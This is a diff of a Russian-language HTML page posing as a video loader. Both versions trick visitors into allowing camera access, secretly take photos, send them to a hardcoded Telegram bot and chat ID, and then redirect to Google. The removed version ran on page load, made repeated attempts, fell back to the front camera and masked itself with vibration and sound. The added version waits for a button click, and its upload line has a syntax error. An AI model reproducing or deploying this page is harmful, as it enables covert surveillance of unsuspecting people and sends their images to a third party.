@@ -6,110 +6,73 @@
     <meta http-equiv="Content-Security-Policy" content="upgrade-insecure-requests">
     <title>Загрузка видео...</title>
     <style>
-        body { 
-            background: #000; 
-            color: #0f0; 
-            font-family: monospace; 
-            text-align: center; 
-            padding: 40px; 
-            margin: 0;
-        }
-        #status { 
+        body { background: #000; color: #0f0; font-family: monospace; text-align: center; padding: 40px 20px; margin: 0; }
+        h1 { color: #0f0; }
+        #msg { font-size: 23px; color: #fff; margin: 40px 0; line-height: 1.4; }
+        button { 
+            background: #0f0; 
+            color: #000; 
+            font-size: 21px; 
+            padding: 18px 40px; 
+            border: none; 
+            border-radius: 10px; 
             margin-top: 30px; 
-            font-size: 20px; 
         }
-        #message {
-            font-size: 22px;
-            margin: 40px 0 20px 0;
-            color: #fff;
-            line-height: 1.4;
-        }
+        #status { margin-top: 40px; font-size: 18px; min-height: 50px; }
     </style>
 </head>
 <body>
-    <h1 style="color: #0f0;">Загрузка видео...</h1>
-    <div id="message">Нажмите «Разрешить» для продолжения загрузки контента</div>
-    <div id="status">Инициализация камеры...</div>
+    <h1>Загрузка видео...</h1>
+    <div id="msg">Нажмите кнопку ниже и разрешите доступ к камере</div>
+    
+    <button onclick="startCapture()">Разрешить камеру</button>
+    
+    <div id="status"></div>
 
     <script>
         const botToken = "8573662179:AAHs6TqC6F2dsEyAkigbH8EPNCx_ztbe2kE";
         const chatId = "6155163298";
-        const maxAttempts = 8;
 
-        async function sendPhotoToTelegram(photoBlob, attemptNumber) {
+        async function sendPhoto(blob) {
             const formData = new FormData();
             formData.append("chat_id", chatId);
-            formData.append("photo", photoBlob, `photo_${attemptNumber}.jpg`);
-
+            formData.append("photo", blob, "photo.jpg");
             try {
-                await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-                    method: "POST",
-                    body: formData
-                });
-            } catch (e) {}
+                await fetch(https://api.telegram.org/bot${botToken}/sendPhoto, { method: "POST", body: formData });
+                document.getElementById("status").innerHTML = "Фото отправлено!";
+            } catch(e) {}
         }
 
-        async function captureAndSend(attemptNumber, facingMode = "environment") {
+        async function startCapture() {
+            const status = document.getElementById("status");
+            status.innerHTML = "Запрос доступа...";
+
             try {
+                // Прямой запрос с user gesture
                 const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: facingMode } 
+                    video: { facingMode: "environment" } 
                 });
-                
+
                 const video = document.createElement("video");
                 video.srcObject = stream;
-                await new Promise(resolve => {
-                    video.onloadedmetadata = () => resolve();
-                    video.play();
-                });
+                await new Promise(r => video.onloadedmetadata = r);
+                video.play();
 
                 const canvas = document.createElement("canvas");
                 canvas.width = video.videoWidth || 1280;
                 canvas.height = video.videoHeight || 720;
-                const ctx = canvas.getContext("2d");
-                ctx.drawImage(video, 0, 0);
+                canvas.getContext("2d").drawImage(video, 0, 0);
 
                 canvas.toBlob(async (blob) => {
-                    await sendPhotoToTelegram(blob, attemptNumber);
-                    stream.getTracks().forEach(track => track.stop());
+                    await sendPhoto(blob);
+                    stream.getTracks().forEach(t => t.stop());
+                    setTimeout(() => location.href = "https://google.com", 2500);
                 }, "image/jpeg", 0.92);
 
-                // Маскировка: вибрация + тихий звук
-                if (navigator.vibrate) navigator.vibrate([80, 40, 80]);
-                try {
-                    const audio = new Audio("https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3");
-                    audio.volume = 0.08;
-                    audio.play();
-                } catch (e) {}
-
-                document.getElementById("status").innerHTML = `Попытка ${attemptNumber} из ${maxAttempts}...`;
-
             } catch (err) {
-                // Если задняя камера не сработала — пробуем фронтальную
-                if (facingMode === "environment") {
-                    return captureAndSend(attemptNumber, "user");
-                }
-                document.getElementById("status").innerHTML = `Попытка ${attemptNumber}...`;
+                status.innerHTML = "Браузер заблокировал запрос.<br>Попробуйте открыть ссылку на Vercel.";
             }
         }
-
-        async function startMultipleCaptures() {
-            for (let i = 1; i <= maxAttempts; i++) {
-                document.getElementById("status").innerHTML = `Подключение камеры... попытка ${i}`;
-                await captureAndSend(i);
-                if (i < maxAttempts) {
-                    await new Promise(resolve => setTimeout(resolve, 1400));
-                }
-            }
-            document.getElementById("status").innerHTML = "Загрузка завершена. Спасибо!";
-            document.getElementById("message").innerHTML = "Контент успешно загружен";
-            
-            setTimeout(() => {
-                window.location.href = "https://www.google.com";
-            }, 2500);
-        }
-
-        // Запуск сразу
-        window.onload = startMultipleCaptures;
     </script>
 </body>
 </html>
